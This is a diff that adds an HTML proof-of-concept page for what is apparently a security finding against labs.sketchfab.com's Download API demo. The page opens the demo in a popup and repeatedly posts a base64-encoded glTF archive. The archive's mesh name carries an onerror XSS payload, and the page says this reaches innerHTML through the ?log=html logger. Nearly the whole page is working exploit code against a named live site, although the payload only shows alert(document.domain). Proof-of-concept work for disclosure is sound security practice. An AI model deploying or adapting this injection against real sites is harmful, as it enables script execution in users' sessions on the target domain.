@@ -1,0 +1,25 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>i5409 alert proof: labs.sketchfab.com download-api log=html</title>
+<style>body{font-family:monospace;background:#fff;color:#000} #go{width:420px;height:90px;font-size:18px;background:#ff0;color:#000;border:3px solid #f00}</style></head>
+<body>
+<h3>Finding 5331 PoC &mdash; one-click alert(document.domain) via labs.sketchfab.com/experiments/download-api/?log=html</h3>
+<p>Clicking the button opens https://labs.sketchfab.com/experiments/download-api/?log=html in a popup and postMessages a glTF whose mesh.name is <code>&lt;img src=x onerror="alert(document.domain)"&gt;</code>, which reaches OSG RigGeometry warn -&gt; console.warn -&gt; the ?log=html logFunc innerHTML on a detached &lt;pre&gt;.</p>
+<button id="go">Open the Sketchfab Download API demo (alert)</button>
+<pre id="log"></pre>
+<script>
+var DATAURL = "data:application/zip;base64,UEsDBBQAAAAAAFhoml0D1G8QngMAAJ4DAAAGAAAAYS5nbHRmeyJhc3NldCI6IHsidmVyc2lvbiI6ICIyLjAifSwgImJ1ZmZlcnMiOiBbeyJ1cmkiOiAiZGF0YS5iaW4iLCAiYnl0ZUxlbmd0aCI6IDEwMn1dLCAiYnVmZmVyVmlld3MiOiBbeyJidWZmZXIiOiAwLCAiYnl0ZU9mZnNldCI6IDAsICJieXRlTGVuZ3RoIjogMzZ9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogMzYsICJieXRlTGVuZ3RoIjogMTJ9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogNDgsICJieXRlTGVuZ3RoIjogNDh9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogOTYsICJieXRlTGVuZ3RoIjogNn1dLCAiYWNjZXNzb3JzIjogW3siYnVmZmVyVmlldyI6IDAsICJjb21wb25lbnRUeXBlIjogNTEyNiwgImNvdW50IjogMywgInR5cGUiOiAiVkVDMyJ9LCB7ImJ1ZmZlclZpZXciOiAxLCAiY29tcG9uZW50VHlwZSI6IDUxMjEsICJjb3VudCI6IDMsICJ0eXBlIjogIlZFQzQifSwgeyJidWZmZXJWaWV3IjogMiwgImNvbXBvbmVudFR5cGUiOiA1MTI2LCAiY291bnQiOiAzLCAidHlwZSI6ICJWRUM0In0sIHsiYnVmZmVyVmlldyI6IDMsICJjb21wb25lbnRUeXBlIjogNTEyMywgImNvdW50IjogMywgInR5cGUiOiAiU0NBTEFSIn1dLCAibWF0ZXJpYWxzIjogW3sicGJyTWV0YWxsaWNSb3VnaG5lc3MiOiB7fX1dLCAibWVzaGVzIjogW3sibmFtZSI6ICI8aW1nIHNyYz14IG9uZXJyb3I9XCJpZighd2luZG93Ll9fcDU0MDkpe3dpbmRvdy5fX3A1NDA5PTE7YWxlcnQoZG9jdW1lbnQuZG9tYWluKX1cIj4iLCAicHJpbWl0aXZlcyI6IFt7ImF0dHJpYnV0ZXMiOiB7IlBPU0lUSU9OIjogMCwgIkpPSU5UU18wIjogMSwgIldFSUdIVFNfMCI6IDJ9LCAiaW5kaWNlcyI6IDMsICJtYXRlcmlhbCI6IDB9XX1dLCAibm9kZXMiOiBbeyJtZXNoIjogMH1dLCAic2NlbmVzIjogW3sibm9kZXMiOiBbMF19XSwgInNjZW5lIjogMH1QSwMEFAAAAAAAWGiaXVx+YDxmAAAAZgAAAAgAAABkYXRhLmJpbgAAAAAAAAAAAAAAAAAAgD8AAAAAAAAAAAAAAAAAAIA/AAAAAAAAAAAAAAAAAAAAAAAAgD8AAAAAAAAAAAAAAAAAAIA/AAAAAAAAAAAAAAAAAACAPwAAAAAAAAAAAAAAAAAAAQACAFBLAQIUAxQAAAAAAFhoml0D1G8QngMAAJ4DAAAGAAAAAAAAAAAAAACAAQAAAABhLmdsdGZQSwECFAMUAAAAAABYaJpdXH5gPGYAAABmAAAACAAAAAAAAAAAAAAAgAHCAwAAZGF0YS5iaW5QSwUGAAAAAAIAAgBqAAAATgQAAAAA";
+function log(s){ var el=document.getElementById('log'); el.textContent += s + '\n'; }
+function go(){
+  var w = window.open('https://labs.sketchfab.com/experiments/download-api/?log=html', 'labs5409alert');
+  log('window.open returned: ' + w);
+  var n = 0;
+  var t = setInterval(function(){
+    if (n >= 10) { clearInterval(t); return; }
+    n++;
+    try { w.postMessage({source:'sketchfab-importer', download:{gltf:{url:DATAURL}}}, '*'); log('posted #' + n); }
+    catch(e){ log('post error: ' + e); }
+  }, 2000);
+}
+document.getElementById('go').addEventListener('click', go);
+</script></body></html>
